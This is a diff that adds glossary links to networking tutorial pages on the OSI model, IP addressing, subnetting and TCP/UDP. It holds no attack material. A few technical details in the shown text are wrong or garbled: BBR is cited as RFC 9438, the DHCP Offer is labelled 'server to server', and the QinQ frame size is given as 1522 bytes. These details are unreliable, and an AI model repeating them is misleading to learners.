@@ -10,7 +10,7 @@
 ## Index
 URL: https://networking.wyattau.com/01-osi-model/
 
-This section covers computer networking fundamentals, from protocol layers to network security. These concepts underpin modern distributed systems and internet infrastructure.
+This section covers computer networking fundamentals, from [protocol](/glossary/) layers to network security. These concepts underpin modern distributed systems and [internet](/glossary/) infrastructure.
 
 # Osi Model
 
@@ -82,13 +82,13 @@ URL: https://networking.wyattau.com/01-osi-model/osi-and-tcp-ip/
 
 ## Overview
 
-Network reference models provide a structured vocabulary for discussing protocol behavior. They are
+Network reference models provide a structured vocabulary for discussing [protocol](/glossary/) behavior. They are
 not implementations -- they are abstractions that help engineers reason about where a particular
 Function belongs in the stack and which protocols interact with which others.
 
 Two models dominate: the **OSI 7-layer model** and the **TCP/IP 4-layer model**. The OSI model is
 the one taught in classrooms and used in documentation. The TCP/IP model is the one that actually
-Describes how the Internet works. Understanding both, and the gaps between them, is essential.
+Describes how the [Internet](/glossary/) works. Understanding both, and the gaps between them, is essential.
 
 ### Why Reference Models Matter for Systems Engineers
 
@@ -99,9 +99,9 @@ Reference models are not academic exercises. They provide:
    troubleshooting.
 2. **A troubleshooting framework.** The layered approach provides a systematic methodology: verify
    physical connectivity first, then link-layer, then network-layer, and so on. This prevents wasted
-   time investigating application code when the cable is unplugged.
+   time investigating application code when the [cable](/glossary/) is unplugged.
 3. **An abstraction boundary.** The transport layer abstracts away the details of IP routing and
-   Ethernet framing. Application developers write to the socket API without knowing whether the
+   [Ethernet](/glossary/) framing. Application developers write to the socket API without knowing whether the
    underlying link is Ethernet, Wi-Fi, or fiber. This is what allows the Internet to work over
    vastly different physical media.
 4. **A mental model for protocol design.** When designing a new protocol, the layered model helps
@@ -132,7 +132,7 @@ This principle explains many design decisions:
 The end-to-end principle is not absolute. Some functions are more efficiently implemented in the
 Network than at the endpoints:
 
-- **Congestion control** benefits from network-level signals (ECN, packet loss) even though the
+- **Congestion control** benefits from network-level signals (ECN, [packet](/glossary/) loss) even though the
   endpoints make the decisions.
 - **Multicast** is impossible without network support -- the endpoints cannot duplicate packets to
   multiple recipients.
@@ -203,7 +203,7 @@ Transmission medium. It is concerned with **bits on the wire** (or fiber, or air
 
 ### Layer 2: Data Link
 
-The data link layer provides node-to-node data transfer on the same physical network segment. It is
+The data link layer provides [node](/glossary/)-to-node data transfer on the same physical network segment. It is
 Responsible for **framing**, MAC addressing, and error detection on the local link.
 
 **Responsibilities:**
@@ -218,7 +218,7 @@ Responsible for **framing**, MAC addressing, and error detection on the local li
 
 - **LLC (Logical Link Control):** 802.2 -- provides an interface to the network layer, handles
   multiplexing of protocols (EtherType). The LLC header is 3 bytes: 1 byte DSAP (Destination Service
-  Access Point), 1 byte SSAP (Source Service Access Point), 1 byte Control field.
+  [Access Point](/glossary/)), 1 byte SSAP (Source Service Access Point), 1 byte Control field.
 - **MAC (Media Access Control):** specific to the physical medium (802.3 for Ethernet, 802.11 for
   Wi-Fi). Defines how devices access the shared medium and how frames are formatted.
 
@@ -226,12 +226,12 @@ Responsible for **framing**, MAC addressing, and error detection on the local li
 
 - **Ethernet (IEEE 802.3):** Dominant wired LAN protocol. Frame format includes 8-byte preamble (7
   bytes sync + 1 byte SFD), 6-byte destination MAC, 6-byte source MAC, 2-byte EtherType (or length
-  in 802.3 frames), payload (46-1500 bytes), 4-byte FCS (CRC-32). Maximum frame size is 1518 bytes
+  in 802.3 frames), [payload](/glossary/) (46-1500 bytes), 4-byte FCS (CRC-32). Maximum frame size is 1518 bytes
   (1522 with 802.1Q VLAN tag, 1522 with QinQ double tagging).
 
 Ethernet addressing uses 48-bit MAC addresses, written as six pairs of hex digits (e.g.,
 `00:11:22:33:44:55`). The first three octets are the Organizationally Unique Identifier (OUI)
-assigned by IEEE to the manufacturer. The first bit of the first octet is the Unicast/Multicast bit
+assigned by IEEE to the manufacturer. The first bit of the first octet is the [Unicast](/glossary/)/Multicast bit
 (0 = unicast, 1 = multicast). The second bit is the Locally Administered bit (0 = universally
 administered, 1 = locally assigned).
 
@@ -244,7 +244,7 @@ administered, 1 = locally assigned).
   Protocol) establishes the link; NCP (Network Control Protocol) negotiates network-layer protocols.
   PPP over Ethernet (PPPoE) is used by many DSL ISPs to encapsulate PPP frames in Ethernet frames.
 
-- **ARP (Address Resolution Protocol):** Maps IP addresses to MAC addresses on the local link. ARP
+- **[ARP (Address Resolution Protocol)](/glossary/):** Maps IP addresses to MAC addresses on the local link. ARP
   operates at layer 2 but carries layer-3 information, making it a classic layer violation.
 
 **PDU:** Frames
@@ -266,23 +266,23 @@ the layer that makes internetworking possible.
 
 **Key protocols:**
 
-- **IPv4 (RFC 791):** 32-bit addresses, connectionless, best-effort delivery. Header is 20-60 bytes
+- **[IPv4](/glossary/) (RFC 791):** 32-bit addresses, connectionless, best-effort delivery. Header is 20-60 bytes
   (20 bytes fixed + up to 40 bytes of options). The Identification, Flags, and Fragment Offset
   fields handle fragmentation. The Protocol field identifies the upper-layer protocol (6=TCP,
   17=UDP, 1=ICMP). The Header Checksum covers only the header (not the data), and is recomputed at
   each hop because the TTL changes.
 
-- **IPv6 (RFC 8200):** 128-bit addresses, simplified 40-byte fixed header, built-in support for
+- **[IPv6](/glossary/) (RFC 8200):** 128-bit addresses, simplified 40-byte fixed header, built-in support for
   extension headers (routing, fragmentation, AH, ESP, destination options). The Flow Label field
   enables routers to identify packets belonging to the same flow for QoS treatment. IPv6 requires
   the source to perform Path MTU Discovery -- routers do not fragment.
 
-- **ICMP (RFC 792):** Used for diagnostics (ping, traceroute) and error reporting (destination
+- **ICMP (RFC 792):** Used for diagnostics ([ping](/glossary/), [traceroute](/glossary/)) and error reporting (destination
   unreachable, time exceeded, redirect, parameter problem). ICMP messages are carried in IP packets
   with Protocol=1 (IPv4) or Next Header=58 (IPv6). Not a transport protocol -- it is a companion to
   IP that provides feedback about the network layer.
 
-- **IPSec:** Provides authentication (AH) and encryption (ESP) at the network layer. Used in VPN
+- **IPSec:** Provides [authentication](/glossary/) (AH) and [encryption](/glossary/) (ESP) at the network layer. Used in VPN
   tunnels (site-to-site, remote access) to secure all traffic between endpoints. IKE (Internet Key
   Exchange) negotiates the security association (SA) parameters.
 
@@ -418,7 +418,7 @@ the services that applications use to communicate over the network.
 - **NTP (RFC 5905):** Network time synchronization. Uses UDP port 123. Stratum levels indicate
   distance from the reference clock (Stratum 1 = directly connected to a reference clock like GPS or
   atomic clock). Precision is 1-10 ms over the Internet, sub-millisecond on LANs.
-- **LDAP (RFC 4511):** Directory service protocol used for authentication, authorization, and
+- **LDAP (RFC 4511):** Directory service protocol used for authentication, [authorization](/glossary/), and
   directory lookups. Microsoft Active Directory is based on LDAP.
 - **SIP (RFC 3261):** Session Initiation Protocol for VoIP and video conferencing. Establishes,
   modifies, and terminates multimedia sessions. Used with SDP (Session Description Protocol) to
@@ -562,7 +562,7 @@ Practice.
 ## Encapsulation and De-encapsulation
 
 As data moves down the protocol stack, each layer adds its own header (and sometimes trailer). This
-Process is called **encapsulation**. At the receiving end, each layer strips its header in reverse
+Process is called **[encapsulation](/glossary/)**. At the receiving end, each layer strips its header in reverse
 Order -- **de-encapsulation**.
 
 ```mermaid
@@ -646,7 +646,7 @@ Following table shows the overhead for common encapsulations:
 For small packets (e.g., VoIP with 20-byte payload), the overhead is proportionally much higher. A
 20-byte VoIP payload in an Ethernet + IPv4 + UDP frame uses 20 + 20 + 8 + 14 + 4 = 66 bytes of
 Overhead, for an efficiency of only 23.3%. This is why header compression (ROHC, ROHCv2) is used on
-Bandwidth-constrained links (cellular, satellite).
+[Bandwidth](/glossary/)-constrained links (cellular, satellite).
 
 ## Layer Violations in Real Protocols
 
@@ -656,7 +656,7 @@ Practice.
 
 ### Common Violations
 
-**NAT (Network Address Translation):** NAT operates at layer 3 (modifying IP addresses) and layer 4
+**[NAT (Network Address Translation)](/glossary/):** NAT operates at layer 3 (modifying IP addresses) and layer 4
 (modifying port numbers). It breaks the end-to-end principle by rewriting addresses in transit.
 Peer-to-peer protocols like SIP and FTP active mode have to work around NAT with techniques like
 STUN, TURN, and PASV mode. NAT also breaks IPsec AH (which covers the IP header in its integrity
@@ -666,10 +666,10 @@ Check) because the IP header is modified after the packet leaves the source.
 To test reachability (layer 7 concept). `traceroute` uses ICMP Time Exceeded to discover the path
 (layer 3 concept). Path MTU Discovery (RFC 1191) uses ICMP Fragmentation Needed messages to
 Negotiate packet size. ICMP Redirect messages (type 5, code 0) instruct a host to use a different
-Gateway -- this is a layer-3 routing function performed by an ICMP message.
+[Gateway](/glossary/) -- this is a layer-3 routing function performed by an ICMP message.
 
 **ARP:** ARP maps layer-3 addresses (IP) to layer-2 addresses (MAC). It is a layer-2 protocol that
-Carries layer-3 information. ARP uses Ethernet broadcast (ff:ff:ff:ff:ff:ff) to reach all hosts on
+Carries layer-3 information. ARP uses Ethernet [broadcast](/glossary/) (ff:ff:ff:ff:ff:ff) to reach all hosts on
 the segment, but the payload contains an IP address. In IPv6, NDP (Neighbor Discovery Protocol) uses
 ICMPv6 for the same purpose, further blurring the boundary.
 
@@ -710,7 +710,7 @@ Layer violations are not mistakes. They occur because:
 1. **Performance:** Processing at a lower layer can be faster (e.g., MPLS label switching vs full IP
    routing table lookup). Hardware implementations at lower layers are faster than software
    implementations at higher layers.
-2. **Firewall traversal:** Protocols embed their signaling inside other protocols to bypass
+2. **[Firewall](/glossary/) traversal:** Protocols embed their signaling inside other protocols to bypass
    middleboxes (e.g., SIP over UDP, FTP data connections, HTTP CONNECT tunneling). This is a
    consequence of middleboxes violating the end-to-end principle.
 3. **Deployment reality:** NAT, firewalls, and load balancers all operate between layers and modify
@@ -740,7 +740,7 @@ When a user clicks a link in their browser, data flows through the stack as foll
    table, and re-encapsulate with new Ethernet headers for the next hop
 2. The IP source and destination addresses remain unchanged throughout transit; only the link-layer
    addresses change at each hop
-3. The TTL is decremented by 1 at each router. If TTL reaches 0, the router sends an ICMP Time
+3. The TTL is decremented by 1 at each [router](/glossary/). If TTL reaches 0, the router sends an ICMP Time
    Exceeded message back to the source
 
 **Receiving side:**
@@ -751,7 +751,7 @@ When a user clicks a link in their browser, data flows through the stack as foll
    local address, strips the IP header, and passes the TCP segment to the transport layer
 3. **Transport layer:** TCP reassembles segments in order, acknowledges receipt, delivers data to
     the application socket identified by the destination port
-4. **Application layer:** Web server receives the HTTP request on the listening socket and
+4. **Application layer:** Web [server](/glossary/) receives the HTTP request on the listening socket and
     constructs a response (200 OK with HTML content)
 
 ## Practical Implications
@@ -764,11 +764,11 @@ have root causes at another:
 | Symptom                        | Likely Layer  | Diagnostic Tool            |
 | ------------------------------ | ------------- | -------------------------- |
 | No link light                  | Physical      | `ethtool`Cable tester      |
-| Wrong VLAN tag                 | Data Link     | `tcpdump -e`Switch CLI     |
-| Packet loss on specific routes | Network       | `traceroute``mtr`          |
+| Wrong VLAN tag                 | Data Link     | `tcpdump -e`[Switch](/glossary/) CLI     |
+| [Packet loss](/glossary/) on specific routes | Network       | `traceroute``mtr`          |
 | Connection refused             | Transport     | `ss -tlnp``nc -zv`         |
 | 502 Bad Gateway                | Application   | `curl -v`Application logs  |
-| High latency on first request  | Transport     | TCP slow start, keep-alive |
+| High [latency](/glossary/) on first request  | Transport     | TCP slow start, keep-alive |
 | Intermittent connectivity      | Physical/Link | Cable, duplex mismatch     |
 | ARP flux / MAC flapping        | Data Link     | `arp -a`Switch logs        |
 | MTU black hole                 | Network       | `ping -M do -s 1472`ICMP   |
@@ -777,7 +777,7 @@ have root causes at another:
 </div>
 
 :::tip
-Checking IP configuration. Verify IP connectivity before checking TCP ports. Verify TCP connectivity
+Checking [IP configuration](/glossary/). Verify IP connectivity before checking TCP ports. Verify TCP connectivity
 before debugging application-level issues. This systematic approach saves time and prevents
 Misdiagnosis.
 
@@ -787,7 +787,7 @@ Misdiagnosis.
    protocol stack in production implements all seven layers distinctly. Arguments about "which layer
    is X" are unproductive. The model is a tool for understanding, not a standard for implementation.
 
-2. **Confusing logical and physical topology.** A layer-3 IP network can span multiple layer-2
+2. **Confusing logical and physical [topology](/glossary/).** A layer-3 IP network can span multiple layer-2
    broadcast domains connected by routers. A layer-2 VLAN can span multiple physical switches. The
    topology at each layer is independent. Understanding this distinction is essential for designing
    and troubleshooting networks.
@@ -871,7 +871,7 @@ subnet, and inter-VLAN routing requires a layer-3 device (router or layer-3 swit
 ### Spanning Tree Protocol (STP)
 
 STP (IEEE 802.1D) prevents loops in layer-2 networks by blocking redundant paths. STP elects a root
-Bridge and calculates the shortest path from each bridge to the root, blocking all other paths. If
+[Bridge](/glossary/) and calculates the shortest path from each bridge to the root, blocking all other paths. If
 the active path fails, STP unblocks a redundant path.
 
 STP convergence can take 30-50 seconds (by default), during which traffic is disrupted. Rapid
@@ -950,7 +950,7 @@ The OSI model is a conceptual map of network communication: seven layers, each w
 ## Index
 URL: https://networking.wyattau.com/02-ip-addressing/
 
-This section covers computer networking fundamentals, from protocol layers to network security. These concepts underpin modern distributed systems and internet infrastructure.
+This section covers computer networking fundamentals, from [protocol](/glossary/) layers to network security. These concepts underpin modern distributed systems and [internet](/glossary/) infrastructure.
 
 # Ip Addressing
 
@@ -1021,8 +1021,8 @@ URL: https://networking.wyattau.com/02-ip-addressing/ip-addressing/
 
 IP addressing is the mechanism by which hosts are identified and located on an IP network. Every
 Networked device must have an IP address to participate in IP communication. This section covers
-IPv4 and IPv6 addressing, subnetting, NAT, DHCP, and ARP -- the foundational addressing
-Infrastructure of the Internet.
+[IPv4](/glossary/) and [IPv6](/glossary/) addressing, subnetting, NAT, DHCP, and ARP -- the foundational addressing
+Infrastructure of the [Internet](/glossary/).
 
 ## IPv4 Address Structure
 
@@ -1038,7 +1038,7 @@ Bits:    [31    24][23    16][15     8][7      0]
 ```
 
 The total IPv4 address space is $2^{32} = 4,294,967,296$ addresses. This was considered sufficient
-in the 1970s but is grossly inadequate for today"s Internet, where every smartphone, server, VM, and
+in the 1970s but is grossly inadequate for today"s Internet, where every smartphone, [server](/glossary/), VM, and
 Container needs an address.
 
 ### Binary Representation
@@ -1071,11 +1071,11 @@ Quick reference for binary-to-decimal conversion:
 | --------------- | --------------------------------------------------------- |
 | 0.0.0.0         | Unspecified source (used in DHCP requests, default route) |
 | 127.0.0.1       | Loopback (localhost) -- packets never leave the host      |
-| 255.255.255.255 | Limited broadcast (all hosts on the local segment)        |
+| 255.255.255.255 | Limited [broadcast](/glossary/) (all hosts on the local segment)        |
 | 169.254.0.0/16  | Link-local (APIPA -- automatic when DHCP fails)           |
 | 224.0.0.0/4     | Multicast (224.0.0.0-239.255.255.255)                     |
 | 240.0.0.0/4     | Reserved (formerly Class E, 240.0.0.0-255.255.255.255)    |
-| 192.0.0.0/24    | IETF Protocol Assignments                                 |
+| 192.0.0.0/24    | IETF [Protocol](/glossary/) Assignments                                 |
 | 192.0.2.0/24    | Documentation (RFC 5737, TEST-NET-1)                      |
 | 198.51.100.0/24 | Documentation (RFC 5737, TEST-NET-2)                      |
 | 203.0.113.0/24  | Documentation (RFC 5737, TEST-NET-3)                      |
@@ -1350,7 +1350,7 @@ Maintaining a translation table to map return traffic.
 
 **SNAT (Source NAT):** Rewrites the source IP address of outgoing packets. This is the most common
 Form of NAT, used by home routers and corporate firewalls. The internal host 192.168.1.100 sends a
-Packet to 203.0.113.50; the NAT device rewrites the source to its public IP 203.0.113.1 and records
+[Packet](/glossary/) to 203.0.113.50; the NAT device rewrites the source to its public IP 203.0.113.1 and records
 the mapping.
 
 **DNAT (Destination NAT):** Rewrites the destination IP address of incoming packets. Used for port
@@ -1363,7 +1363,7 @@ IP, internal port) to (public IP, public port).
 **Static NAT:** A fixed, one-to-one mapping between a private IP and a public IP. Used for servers
 That need a consistent public IP address.
 
-**Double NAT:** NAT applied twice (e.g., ISP CGNAT + customer router NAT). Causes issues with
+**Double NAT:** NAT applied twice (e.g., ISP CGNAT + customer [router](/glossary/) NAT). Causes issues with
 Inbound connections, peer-to-peer protocols, and some games.
 
 ### NAT Translation Table Example
@@ -1399,7 +1399,7 @@ nft add rule nat prerouting iif eth0 tcp dport 80 dnat to 192.168.1.10:80
 
 1. **Breaks end-to-end connectivity.** Incoming connections cannot reach internal hosts unless
    explicitly forwarded. This breaks peer-to-peer protocols (BitTorrent, WebRTC, SIP).
-2. **Breaks protocols that embed IP addresses in the payload.** FTP active mode, SIP, and IPsec
+2. **Breaks protocols that embed IP addresses in the [payload](/glossary/).** FTP active mode, SIP, and IPsec
    (without NAT traversal) fail through NAT because the payload contains IP addresses that are not
    rewritten. ALGs (Application Layer Gateways) attempt to fix this but are often buggy.
 3. **Stateful.** NAT devices maintain per-connection state. High connection rates exhaust NAT
@@ -1426,8 +1426,8 @@ DHCP uses four messages to assign an address:
 
 1. **Discover (client to server, broadcast):** Client broadcasts DHCPDISCOVER to 255.255.255.255 on
    UDP port 67, seeking available DHCP servers. The source IP is 0.0.0.0 (unconfigured).
-2. **Offer (server to server, broadcast/unicast):** DHCP server responds with DHCPOFFER containing
-   an offered IP address, subnet mask, lease duration, and other options (gateway, DNS servers). The
+2. **Offer (server to server, broadcast/[unicast](/glossary/)):** DHCP server responds with DHCPOFFER containing
+   an offered IP address, subnet mask, lease duration, and other options ([gateway](/glossary/), DNS servers). The
    server may broadcast or unicast depending on the client's capabilities.
 3. **Request (client to server, broadcast):** Client broadcasts DHCPREQUEST to accept the offer. If
    multiple servers offered addresses, this implicitly declines the others.
@@ -1526,7 +1526,7 @@ apt install kea-dhcp4-server
 ## ARP (Address Resolution Protocol)
 
 ARP resolves IP addresses to MAC addresses on the local network segment. A host must know the
-Destination MAC address to construct an Ethernet frame. ARP is defined in RFC 826.
+Destination MAC address to construct an [Ethernet](/glossary/) frame. ARP is defined in RFC 826.
 
 ### ARP Operation
 
@@ -1634,7 +1634,7 @@ without a corresponding request. Some implementations ignore gratuitous ARPs as 
 
 ### ARP Spoofing
 
-ARP has no authentication. Any host on the local segment can send a forged ARP reply claiming to be
+ARP has no [authentication](/glossary/). Any host on the local segment can send a forged ARP reply claiming to be
 another IP address. This is called **ARP spoofing** or **ARP poisoning** and enables:
 
 - **Man-in-the-middle attacks:** The attacker claims to be the default gateway, intercepting all
@@ -1652,7 +1652,7 @@ Mitigations include:
 
 ## IPv6 Addressing
 
-IPv6 addresses are **128 bits**, represented as eight groups of four hexadecimal digits separated by
+IPv6 addresses are **128 bits**, represented as eight groups of four [hexadecimal](/glossary/) digits separated by
 Colons:
 
 ```
@@ -1788,11 +1788,11 @@ DNS64 synthesizes AAAA records for IPv4-only hosts by embedding the IPv4 address
    is not assignable to a host. The first usable host is 192.168.1.1.
 
 3. **NAT is not a security feature.** NAT provides accidental address obscurity but does not provide
-   security. A stateful firewall provides security. NAT without a firewall provides no meaningful
+   security. A stateful [firewall](/glossary/) provides security. NAT without a firewall provides no meaningful
    protection against determined attackers. NAT was invented to address IPv4 address scarcity, not
    for security.
 
-4. **Forgetting about ARP when troubleshooting connectivity.** If you can ping by IP but not by
+4. **Forgetting about ARP when troubleshooting connectivity.** If you can [ping](/glossary/) by IP but not by
    name, that is a DNS problem. If you cannot ping a host on the same subnet, check ARP. If ARP
    shows an incomplete entry, the host may be down or a firewall is blocking ARP.
 
@@ -1808,7 +1808,7 @@ DNS64 synthesizes AAAA records for IPv4-only hosts by embedding the IPv4 address
 
 7. **Ignoring link-local addressing.** Link-local addresses (`169.254.0.0/16` in IPv4, `fe80::/10`
    in IPv6) are used for critical protocols (ARP in IPv4, NDP in IPv6, mDNS, LLMNR). If link-local
-   communication is blocked by a firewall or switch configuration, these protocols fail silently.
+   communication is blocked by a firewall or [switch](/glossary/) configuration, these protocols fail silently.
 
 8. **Subnet overlap in multi-NIC hosts.** If a host has interfaces on overlapping subnets (e.g.,
    eth0: 192.168.1.0/24 and eth1: 192.168.1.0/24), the routing table may route traffic out the wrong
@@ -1992,12 +1992,12 @@ URL: https://networking.wyattau.com/02-ip-addressing/subnetting-workshop/
 
 Subnetting is the process of dividing a single IP network into smaller, more manageable
 Sub-networks. Every systems engineer needs fluency in subnetting -- it is non-negotiable for network
-Design, troubleshooting, firewall rule authoring, and certification exams. This workshop covers the
-Binary method, VLSM, route summarization, wildcard masks, IPv6 subnetting, and a systematic approach
+Design, troubleshooting, [firewall](/glossary/) rule authoring, and certification exams. This workshop covers the
+Binary method, VLSM, route summarization, wildcard masks, [IPv6](/glossary/) subnetting, and a systematic approach
 to subnet planning.
 
 The core skill is answering this question: given a network and a requirement, find the subnet mask,
-Network address, broadcast address, and usable host range. This document provides the method,
+Network address, [broadcast](/glossary/) address, and usable host range. This document provides the method,
 Practice, and reference material to develop that skill.
 
 ## Binary Method: Step by Step
@@ -2290,7 +2290,7 @@ Remaining: `192.168.2.168` through `192.168.3.255` for future use.
 
 Route summarization (also called route aggregation or supernetting) is the reverse of subnetting.
 Instead of splitting one network into many, you combine multiple networks into a single
-Advertisement. This reduces routing table size and hides topology changes.
+Advertisement. This reduces routing table size and hides [topology](/glossary/) changes.
 
 ### Method
 
@@ -2342,7 +2342,7 @@ Our summary starts at `.16` and covers `.16`, `.17`, `.18`, `.19` -- correct.
 
 ### Longest Prefix Match
 
-When a router has both a specific route and a summary route, it uses the **longest prefix match**
+When a [router](/glossary/) has both a specific route and a summary route, it uses the **longest prefix match**
 Rule. For example:
 
 ```
@@ -2437,7 +2437,7 @@ Anything. This matches `172.16.4.0/22` exactly.
 
 ### Subnetting a /48
 
-The standard enterprise IPv6 allocation from a RIR (Regional Internet Registry) is a `/48`. The RFC
+The standard enterprise IPv6 allocation from a RIR (Regional [Internet](/glossary/) Registry) is a `/48`. The RFC
 6177 recommendation is to give each site a `/48`. Within a site, you subnet the `/48` into `/64`s
 for individual LAN segments.
 
@@ -2500,7 +2500,7 @@ Within the datacenter `/60`:
 
 | Feature            | SLAAC (RFC 4862)                                | DHCPv6                |
 | ------------------ | ----------------------------------------------- | --------------------- |
-| Address assignment | Host generates from prefix                      | Server assigns        |
+| Address assignment | Host generates from prefix                      | [Server](/glossary/) assigns        |
 | Privacy            | EUI-64 exposes MAC; RFC 7217 adds randomization | Can assign random     |
 | Control            | Stateless                                       | Stateful or stateless |
 | DNS                | Requires RDNSS (RFC 8106)                       | DHCPv6 provides       |
@@ -2519,7 +2519,7 @@ Integration) and SLAAC with privacy extensions (RFC 7217) for client devices (si
 1. **All LAN segments must be `/64`.** This is not a suggestion. RFC 7421 explains why: many IPv6
    features (NDP, SLAAC, EUI-64) assume `/64`. Do not subnet a LAN to `/112` or `/120` just because
    you think you will not need 2^64 addresses. The address space is vast; use it as designed.
-2. **Point-to-point links should also be `/64`.** Unlike IPv4 where you use `/31` or `/32`IPv6
+2. **Point-to-point links should also be `/64`.** Unlike [IPv4](/glossary/) where you use `/31` or `/32`IPv6
    point-to-point links get a full `/64`. There is no address scarcity.
 3. **Loopback addresses are `/128`.** The loopback `::1/128` is a single address, not a subnet.
 
@@ -2675,7 +2675,7 @@ Subnet mask: `255.255.0.0` = `/16`.
 ### Step 1: Inventory
 
 Document every location, every VLAN, every point-to-point link, and every special requirement (DMZ,
-Management, load balancer VIPs, anycast, etc.). Get actual host counts, not guesses. Query your
+Management, [load balancer](/glossary/) VIPs, anycast, etc.). Get actual host counts, not guesses. Query your
 Monitoring system, CMDB, or do a physical walkthrough.
 
 ### Step 2: Assign Blocks by Region/Site
@@ -2747,7 +2747,7 @@ this automatically.
 
 ### 4. Ignoring Gateway Addresses
 
-Remember to account for the default gateway when counting usable hosts. If you need 30 end hosts,
+Remember to account for the default [gateway](/glossary/) when counting usable hosts. If you need 30 end hosts,
 You actually need 31 addresses (30 hosts + 1 gateway), which means you need a `/27` (30 usable). But
 `/27` gives you exactly 30 usable addresses, which is cutting it too close. Use `/26` (62 usable)
 For 30 hosts.
@@ -2797,7 +2797,7 @@ docker run --network my-network --ip 172.18.0.10 nginx
 docker run --network my-network --ip 172.18.0.11 redis
 ```
 
-Default Docker networks use `172.17.0.0/16` (bridge), and each additional custom network gets the
+Default Docker networks use `172.17.0.0/16` ([bridge](/glossary/)), and each additional custom network gets the
 Next available `/16` from `172.18.0.0/16`, `172.19.0.0/16`. Etc. Be aware of potential overlap with Your
 existing infrastructure when choosing Docker subnets.
 
@@ -2812,7 +2812,7 @@ kubeadm init \
   --service-cidr=10.96.0.0/12
 ```
 
-Each node gets a `/24` from the pod CIDR (with 254 usable IPs per node). Ensure the pod CIDR is
+Each [node](/glossary/) gets a `/24` from the pod CIDR (with 254 usable IPs per node). Ensure the pod CIDR is
 Large enough for your maximum node count. For 100 nodes, you need at least a `/16` (256 `/24`
 Subnets).
 
@@ -2869,7 +2869,7 @@ Subnetting is dividing a network into smaller, manageable pieces. Think of an IP
 ## Index
 URL: https://networking.wyattau.com/03-tcp-udp/
 
-This section covers computer networking fundamentals, from protocol layers to network security. These concepts underpin modern distributed systems and internet infrastructure.
+This section covers computer networking fundamentals, from [protocol](/glossary/) layers to network security. These concepts underpin modern distributed systems and [internet](/glossary/) infrastructure.
 
 # Tcp Udp
 
@@ -2942,7 +2942,7 @@ this unreliable foundation to provide the reliability that applications need.
 
 The transport layer is also where **multiplexing** happens. Multiple applications on the same host
 can communicate over the network simultaneously because the transport layer uses port numbers to
-Demultiplex incoming packets to the correct application socket. This is why you can run a web server
+Demultiplex incoming packets to the correct application socket. This is why you can run a web [server](/glossary/)
 (port 80), a database (port 5432), and an SSH daemon (port 22) on the same machine simultaneously.
 
 The socket API is the standard interface for transport-layer communication. Defined in BSD Unix in
@@ -2951,7 +2951,7 @@ Socket API is the de facto standard across all operating systems.
 
 ## UDP (User Datagram Protocol)
 
-UDP (RFC 768) is the simplest transport protocol. It provides a minimal interface: applications send
+UDP (RFC 768) is the simplest transport [protocol](/glossary/). It provides a minimal interface: applications send
 and receive datagrams with no guarantees of delivery, ordering, or duplicate suppression.
 
 ### UDP Header
@@ -2974,7 +2974,7 @@ The UDP header is 8 bytes -- the smallest of any transport protocol:
   not respond.
 - **Destination Port (16 bits):** Required. Identifies the receiving process.
 - **Length (16 bits):** Total length of the UDP header and data. Minimum is 8 (header only).
-- **Checksum (16 bits):** Optional in IPv4 (zero means "not computed"), mandatory in IPv6. Covers
+- **Checksum (16 bits):** Optional in [IPv4](/glossary/) (zero means "not computed"), mandatory in [IPv6](/glossary/). Covers
   the UDP header, data, and a pseudo-header (source/destination IP, protocol number, length). The
   pseudo-header binds the UDP checksum to specific IP endpoints, preventing a misdirected datagram
   from being accepted.
@@ -2991,18 +2991,18 @@ The UDP header is 8 bytes -- the smallest of any transport protocol:
   receive buffer fills up, and new datagrams are discarded. `ss -uanp` shows the receive queue
   depth.
 - **No congestion control:** UDP sends as fast as the application produces data, which can cause
-  packet loss on congested networks. This is why UDP-based protocols that send at high rates (e.g.,
+  [packet](/glossary/) loss on congested networks. This is why UDP-based protocols that send at high rates (e.g.,
   video streaming, VPNs) must implement their own congestion control.
 - **Low overhead:** 8-byte header vs 20-byte minimum for TCP. No connection establishment or
-  teardown latency. A single UDP datagram requires one packet in each direction, compared to TCP's
+  teardown [latency](/glossary/). A single UDP datagram requires one packet in each direction, compared to TCP's
   three-way handshake (3 packets) plus data transfer.
 
 ### Maximum UDP Payload
 
-The theoretical maximum UDP payload is 65,527 bytes (65,535 total minus 8-byte header). In practice:
+The theoretical maximum UDP [payload](/glossary/) is 65,527 bytes (65,535 total minus 8-byte header). In practice:
 
 - **IPv4:** The payload must fit within the path MTU minus IP header (20 bytes) and UDP header (8
-  bytes). Over standard Ethernet, the safe maximum is $1500 - 20 - 8 = 1472$ bytes. Larger datagrams
+  bytes). Over standard [Ethernet](/glossary/), the safe maximum is $1500 - 20 - 8 = 1472$ bytes. Larger datagrams
   are fragmented by the source. Fragmented UDP is unreliable -- if any fragment is lost, the entire
   datagram is lost.
 - **IPv6:** IPv6 requires the source to perform Path MTU Discovery. Fragmentation is only performed
@@ -3021,7 +3021,7 @@ UDP is the right choice when:
 2. **The application implements its own reliability.** QUIC, WebRTC, and DNS (over TCP for zone
    transfers) implement reliability at the application layer, using UDP as a substrate. QUIC adds
    congestion control, reliability, and ordering on top of UDP.
-3. **Multicast/broadcast delivery is required.** UDP supports multicast and broadcast addressing.
+3. **Multicast/[broadcast](/glossary/) delivery is required.** UDP supports multicast and broadcast addressing.
    TCP does not. Streaming protocols (IPTV), discovery protocols (mDNS, SSDP), and financial market
    data feeds use UDP multicast.
 4. **Simple request-response with small payloads.** DNS queries, NTP, and SNMP use UDP because the
@@ -3087,7 +3087,7 @@ UDP flows without keepalives will lose their NAT mappings.
 ## TCP (Transmission Control Protocol)
 
 TCP (RFC 793) provides reliable, ordered, error-checked, byte-stream delivery between two endpoints.
-It is the workhorse of the Internet -- virtually every non-real-time application uses TCP.
+It is the workhorse of the [Internet](/glossary/) -- virtually every non-real-time application uses TCP.
 
 ### TCP Connection Management
 
@@ -3313,7 +3313,7 @@ Mechanism:
 #### Window Scaling
 
 The original TCP header has a 16-bit window field, limiting the window to 65,535 bytes. At high
-Bandwidth-delay products (e.g., satellite links, long-haul fiber), this limits throughput.
+[Bandwidth](/glossary/)-delay products (e.g., satellite links, long-haul fiber), this limits [throughput](/glossary/).
 
 The **Window Scaling** option (RFC 7323) allows the window to be scaled by a factor of
 $2^{\mathrm{scale}}$ Where scale ranges from 0 to 14:
@@ -3419,7 +3419,7 @@ Segments were lost.
 #### BBR (Bottleneck Bandwidth and RTT)
 
 BBR (Google, 2016, RFC 9438) is a congestion control algorithm that models the network path rather
-than relying solely on packet loss as a congestion signal. Traditional algorithms (Reno, CUBIC)
+than relying solely on [packet loss](/glossary/) as a congestion signal. Traditional algorithms (Reno, CUBIC)
 Treat loss as congestion and reduce `cwnd`. BBR instead estimates two parameters:
 
